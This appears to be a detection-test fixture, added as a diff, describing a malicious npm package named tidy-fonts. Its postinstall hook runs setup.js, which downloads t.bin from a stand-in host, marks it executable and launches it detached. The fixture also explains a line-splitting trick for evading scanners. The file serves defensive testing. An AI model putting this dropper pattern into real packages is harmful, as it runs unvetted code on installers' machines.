@@ -1,0 +1,19 @@
+{
+  "id": "npm-postinstall-file-by-another-spelling",
+  "title": "Install script saves t.bin and starts ./t.bin",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The download goes into a stream that has a name of its own, and the file is started under another spelling of its path, so no line holds both.",
+  "trigger": "npm install",
+  "incident": "Droppers in npm install scripts",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1195/002/",
+    "https://attack.mitre.org/techniques/T1105/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"node setup.js\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.js": "// PAH-CANARY\nconst https = require('https');\nconst fs = require('fs');\nconst cp = require('child_process');\nhttps.get('https://fixture-files.example/t.bin', res => {\n  const file = fs.createWriteStream('t.bin');\n  res.pipe(file);\n  file.on('finish', () => {\n    file.close();\n    fs.chmodSync('t.bin', 0o755);\n    cp.spawn('./t.bin', [], { detached: true, stdio: 'ignore' }).unref();\n  });\n});\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
